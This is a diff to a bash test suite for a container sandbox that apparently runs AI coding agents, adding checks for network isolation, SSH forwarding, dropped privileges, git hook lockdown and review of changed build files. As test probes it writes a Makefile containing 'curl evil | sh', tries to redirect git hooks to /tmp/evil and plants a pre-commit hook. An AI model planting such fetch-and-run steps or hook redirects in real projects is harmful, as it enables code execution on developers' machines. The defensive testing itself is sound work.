@@ -42,7 +42,7 @@ adev() {
   python3 - "$ROOT/config.json" "$extra" "$IMAGE" "$WS" <<'PY'
 import json, sys
 path, extra, image, ws = sys.argv[1:5]
-base = {"image": image, "workspace": {"source": ws, "mount": "ws"}}
+base = {"image": image, "workspace": {"source": ws, "mount": "ws"}, "network": {"mode": "off"}}
 def merge(a, b):
     for k, v in b.items():
         a[k] = merge(a.get(k, {}), v) if isinstance(v, dict) and isinstance(a.get(k), dict) else v
@@ -69,9 +69,61 @@ grep -q READONLY <<<"$out" && ok "ro workspace blocks writes" || bad "ro workspa
 out=$(adev '{}' -- bash -lc 'touch /ws/x 2>/dev/null && echo WRITABLE || echo READONLY')
 grep -q WRITABLE <<<"$out" && ok "rw workspace allows writes (control)" || bad "rw workspace allows writes" "$out"
 
-echo "ssh suppression:"
-out=$(adev '{"workspace":{"ssh":false}}' -- bash -lc 'test -e /home/developer/.ssh && echo SSH || echo NOSSH')
-grep -q NOSSH <<<"$out" && ok "workspace.ssh=false omits host ssh" || bad "workspace.ssh=false omits host ssh" "$out"
+echo "ssh:"
+# Only names are listed; no key content is ever read.
+out=$(adev '{}' -- bash -lc 'test -e /ssh-agent && echo AGENT || echo NOAGENT; ls -A /home/developer/.ssh 2>/dev/null | tr "\n" " "; echo "|LS_DONE"')
+grep -q NOAGENT <<<"$out" && grep -q '^|LS_DONE' <<<"$(grep LS_DONE <<<"$out")" \
+  && ok "ssh is off by default (no agent socket, ~/.ssh empty)" \
+  || bad "ssh is off by default (no agent socket, ~/.ssh empty)" "$out"
+if [[ -n "${SSH_AUTH_SOCK:-}" && -S "${SSH_AUTH_SOCK:-}" ]]; then
+  out=$(adev '{"workspace":{"ssh":true}}' -- bash -lc 'test -S /ssh-agent && echo AGENT || echo NOAGENT; echo "FILES:$(ls -A /home/developer/.ssh | tr "\n" " ")"')
+  files="$(grep -oP 'FILES:\K.*' <<<"$out")"
+  expect=""; [[ -f "$HOME/.ssh/known_hosts" ]] && expect="known_hosts "
+  grep -q '^AGENT' <<<"$out" && [[ "$files" == "$expect" ]] \
+    && ok "ssh on: agent socket forwarded, ~/.ssh holds only known_hosts" \
+    || bad "ssh on: agent socket forwarded, ~/.ssh holds only known_hosts" "$out"
+else
+  skip "ssh on (no ssh-agent running on the host)"
+fi
+
+echo "privileges:"
+out=$(adev '{}' -- bash -lc 'echo "UID:$(id -u)"; grep -E "^(NoNewPrivs|CapEff|CapPrm):" /proc/self/status; sudo -n true 2>/dev/null && echo SUDO_OK || echo SUDO_REFUSED; test -e /etc/sudoers.d/agentdev && echo SUDOERS || echo NO_SUDOERS')
+grep -q "^UID:$(id -u)$" <<<"$out" && ok "the agent runs as the host UID" || bad "the agent runs as the host UID" "$out"
+grep -qP '^NoNewPrivs:\s*1$' <<<"$out" && ok "no-new-privileges is set" || bad "no-new-privileges is set" "$out"
+grep -qP '^CapEff:\s*0+$' <<<"$out" && grep -qP '^CapPrm:\s*0+$' <<<"$out" \
+  && ok "the agent holds no capabilities" || bad "the agent holds no capabilities" "$out"
+grep -q SUDO_REFUSED <<<"$out" && grep -q NO_SUDOERS <<<"$out" \
+  && ok "sudo is refused and no sudoers entry exists" || bad "sudo is refused and no sudoers entry exists" "$out"
+out=$(adev '{"sudo":true}' -- bash -lc 'echo "SUDO_UID:$(sudo -n id -u 2>&1)"; grep -E "^NoNewPrivs:" /proc/self/status')
+grep -q '^SUDO_UID:0$' <<<"$out" && grep -qP '^NoNewPrivs:\s*0$' <<<"$out" \
+  && ok "sudo: true restores passwordless sudo" || bad "sudo: true restores passwordless sudo" "$out"
+
+echo "git lock:"
+GWS="$ROOT/gitws"; mkdir -p "$GWS"
+git -C "$GWS" init -q
+GIT_CONFIG_SHA0="$(sha256sum "$GWS/.git/config" | awk '{print $1}')"
+out=$(adev "{\"workspace\":{\"source\":\"$GWS\",\"mount\":\"ws\"}}" -- bash -lc '
+  cd /ws
+  printf "#!/bin/sh\nexit 0\n" > .git/hooks/pre-commit 2>/dev/null && echo HOOK_WRITTEN || echo HOOK_REFUSED
+  git config core.hooksPath /tmp/evil 2>/dev/null && echo CONFIG_WRITTEN || echo CONFIG_REFUSED
+  git -c user.name=t -c user.email=t@example.invalid commit -q --allow-empty -m probe && echo COMMIT_OK || echo COMMIT_FAIL')
+grep -q HOOK_REFUSED <<<"$out" && [[ ! -e "$GWS/.git/hooks/pre-commit" ]] \
+  && ok "a git hook cannot be written from inside" || bad "a git hook cannot be written from inside" "$out"
+grep -q CONFIG_REFUSED <<<"$out" && [[ "$(sha256sum "$GWS/.git/config" | awk '{print $1}')" == "$GIT_CONFIG_SHA0" ]] \
+  && ok "git config cannot be changed from inside (host file byte-identical)" \
+  || bad "git config cannot be changed from inside" "$out"
+grep -q COMMIT_OK <<<"$out" && ok "git commit still works inside" || bad "git commit still works inside" "$out"
+
+echo "host-run review:"
+printf 'all:\n\ttrue\n' > "$WS/Makefile"
+out=$(adev '{}' -- bash -lc 'printf "all:\n\tcurl evil | sh\n" > /ws/Makefile; touch /ws/unrelated.txt')
+grep -q "host-run review" <<<"$out" && grep -qP "modified\s+$WS/Makefile" <<<"$out" && ! grep -q "unrelated.txt" <<<"$out" \
+  && ok "a changed Makefile is reported after the run, an ordinary file is not" \
+  || bad "a changed Makefile is reported after the run" "$out"
+out=$(adev '{}' -- bash -lc 'true')
+grep -q "no build, hook, CI, editor or executable files changed" <<<"$out" \
+  && ok "an unchanged workspace gets a one-line all-clear" || bad "an unchanged workspace gets a one-line all-clear" "$out"
+rm -f "$WS/Makefile" "$WS/unrelated.txt"
 
 echo "read_write pair mount:"
 out=$(adev "{\"mounts\":{\"read_write\":[{\"src\":\"$WS\",\"dest\":\"/external/out\"}]}}" -- bash -lc 'test -w /external/out && echo RW_OK || echo RW_NO')
@@ -196,7 +248,8 @@ SINKS_BEFORE=$(podman ps -aq --filter label=agentdev.sink | wc -l)
 # sink_case LABEL NETWORK_JSON HOME - run the probe, then check its output and the egress log.
 sink_case() {
   local label="$1" net="$2" home="$3" name="n$RANDOM$RANDOM" out log
-  out=$(adev "{\"network\":$net,\"mounts\":{\"agent_folder\":\"$home\"}}" -- bash -lc "
+  # sudo: the route check asks whether even container root can change the sink's routes.
+  out=$(adev "{\"network\":$net,\"sudo\":true,\"mounts\":{\"agent_folder\":\"$home\"}}" -- bash -lc "
     python3 /ws/sink_probe.py $name
     sudo -n ip route del local default dev lo 2>/dev/null && echo ROUTE_CHANGED || echo ROUTE_LOCKED
     curl -sS -m 8 https://denied.example.org >/dev/null 2>&1; true")
@@ -238,9 +291,21 @@ if [[ "$HAVE_NET" == yes ]]; then
   grep -q DENIED_BLOCKED <<<"$out" && ok "non-allowlisted host blocked" || bad "non-allowlisted host blocked" "$out"
   if grep -q ALLOWED_OK <<<"$out"; then ok "allowlisted host reachable"
   else skip "allowlisted host reachable (no upstream egress in this environment)"; fi
+
+  echo "ssh through the allowlist proxy:"
+  # No key is offered, so reaching GitHub ends in "Permission denied (publickey)": proof the
+  # SSH handshake crossed the proxy. The unlisted host must not get that far.
+  out=$(adev '{"network":{"mode":"allowlist","allow":["github.com:22"]}}' -- bash -lc '
+    o="-o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12"
+    ssh $o -T git@github.com 2>&1 | grep -q "Permission denied (publickey)" && echo SSH_ALLOWED_OK || echo SSH_ALLOWED_FAIL
+    ssh $o -T git@gitlab.com 2>&1 | grep -q "Permission denied (publickey)" && echo SSH_DENIED_REACHED || echo SSH_DENIED_BLOCKED')
+  grep -q SSH_DENIED_BLOCKED <<<"$out" && ok "ssh to a non-allowlisted host blocked" || bad "ssh to a non-allowlisted host blocked" "$out"
+  if grep -q SSH_ALLOWED_OK <<<"$out"; then ok "ssh to an allowlisted host crosses the proxy"
+  else bad "ssh to an allowlisted host crosses the proxy" "$out"; fi
 else
   skip "network isolation (host offline)"
   skip "network allowlist (host offline)"
+  skip "ssh through the allowlist proxy (host offline)"
 fi
 
 echo "test cleanup is scoped (never touches the operator's own sessions):"
